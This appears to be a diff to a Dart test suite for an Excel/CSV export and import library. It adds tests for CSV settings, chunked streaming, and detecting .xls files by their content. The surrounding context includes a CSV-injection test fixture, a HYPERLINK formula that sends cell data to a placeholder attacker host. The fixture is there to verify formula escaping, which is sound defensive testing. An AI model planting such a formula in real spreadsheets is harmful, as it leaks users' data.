@@ -8,6 +8,8 @@ import 'package:daravel_excel/src/csv.dart';
 import 'package:daravel_excel/src/zip.dart';
 import 'package:test/test.dart';
 
+import 'support/xls_builder.dart';
+
 final class Student extends Model {
   static final ModelDefinition<Student> definition = ModelDefinition<Student>(
     table: 'students',
@@ -85,6 +87,16 @@ final class ListExport implements FromCollection, WithHeadings {
 
   @override
   List<Object?> headings() => heads;
+}
+
+final class _CustomCsvExport extends ListExport
+    implements WithCustomCsvSettings {
+  _CustomCsvExport(super.rows, this.settings);
+
+  final CsvSettings settings;
+
+  @override
+  CsvSettings getCsvSettings() => settings;
 }
 
 /// [ListExport] with `CsvSettings(escapeFormulas: true)`.
@@ -336,6 +348,41 @@ void main() {
       );
     });
 
+    test('empty rows, custom enclosures and unquoted fields', () async {
+      const rows = [
+        <Object?>[],
+        [''],
+        ['a::b', 'c', null],
+      ];
+      Future<String> write(String enclosure) async {
+        final export = _CustomCsvExport(
+          rows,
+          CsvSettings(
+            delimiter: '||',
+            enclosure: enclosure,
+            lineEnding: '\r\n',
+          ),
+        );
+        return utf8.decode(await Excel.raw(export, ExcelType.csv));
+      }
+
+      expect(await write(''), '\r\n\r\na::b||c||\r\n');
+      expect(await write('::'), '\r\n::::\r\n::a::::b::||::c::||::::\r\n');
+    });
+
+    test('flushes complete CSV rows after crossing the chunk size', () async {
+      final large = 'x' * (64 * 1024 - 3);
+      final chunks = await Excel.stream(
+        ListExport([
+          [large],
+          ['a"b', '🍵'],
+          ['last'],
+        ]),
+        ExcelType.csv,
+      ).toList();
+      expect(chunks.map(utf8.decode), ['"$large"\n"a""b","🍵"\n', '"last"\n']);
+    });
+
     group('escapeFormulas (CWE-1236)', () {
       const hostile = [
         '=HYPERLINK("http://evil.example/?d="&A1,"open")',
@@ -494,6 +541,40 @@ void main() {
         expect(all.last.getAttr<Object?>('score'), 75.5);
       });
     });
+
+    test(
+      'an .xls upload is imported as an .xlsx one, by its content',
+      () async {
+        final xls = xlsFile([
+          (
+            'Siswa',
+            0,
+            [
+              label(0, 0, 'NISN'),
+              label(0, 1, 'Nama Lengkap'),
+              label(0, 2, 'Email'),
+              label(0, 3, 'Nilai'),
+              label(1, 0, '111'),
+              label(1, 1, 'Ana'),
+              number(1, 3, 90),
+              label(2, 0, '222'),
+              label(2, 1, 'Bo'),
+              number(2, 3, 75.5),
+            ],
+          ),
+        ]);
+        await app.run(() async {
+          await Excel.import(
+            StudentsImport(),
+            // A name that says otherwise: the content decides.
+            UploadedFile.fromBytes(xls, name: 'students.xlsx'),
+          );
+          final all = await Student.definition.query().orderBy('nisn').get();
+          expect([for (final s in all) s.name], ['Ana', 'Bo']);
+          expect(all.last.getAttr<Object?>('score'), 75.5);
+        });
+      },
+    );
 
     test('failures name the sheet row; nothing is saved', () async {
       final file = sheet([
